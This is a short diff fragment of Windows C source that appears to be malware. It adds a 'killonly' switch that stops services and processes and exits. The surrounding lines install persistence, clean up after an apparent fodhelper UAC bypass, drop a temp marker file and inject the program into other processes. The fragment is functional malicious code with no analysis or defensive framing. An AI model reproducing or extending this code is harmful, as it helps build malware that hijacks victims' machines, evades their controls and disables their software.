@@ -865,6 +865,7 @@ void entry() {
           ExitProcess(0);
       }
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
+      if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); ExitProcess(0); }
       if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
